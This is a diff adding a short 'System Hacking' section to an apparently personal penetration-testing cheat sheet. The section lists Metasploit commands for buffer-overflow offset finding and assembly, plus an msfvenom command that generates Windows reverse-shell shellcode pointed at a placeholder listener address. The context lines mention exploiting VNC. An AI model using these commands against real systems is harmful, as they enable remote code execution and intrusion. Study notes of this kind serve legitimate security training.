@@ -102,3 +102,12 @@ exit
 # Exploit VNC vulnerability and access VNC
 run vnc
 ```
+
+# System Hacking
+
+| Command | Note |
+|--|--|
+| `/usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 11900` | Generate random piece of bytes. |
+| `/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -l 11900 -q 386F4337` | Finding offset. |
+| `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` | Convert assembly language into hex code. |
+| `msfvenom -p windows/shell_reverse_tcp LHOST=[Local IP Address] LPORT=[Listening Port] EXITFUNC=thread -f c -a x86 -b "\x00"` | Generate Windows shell code. |
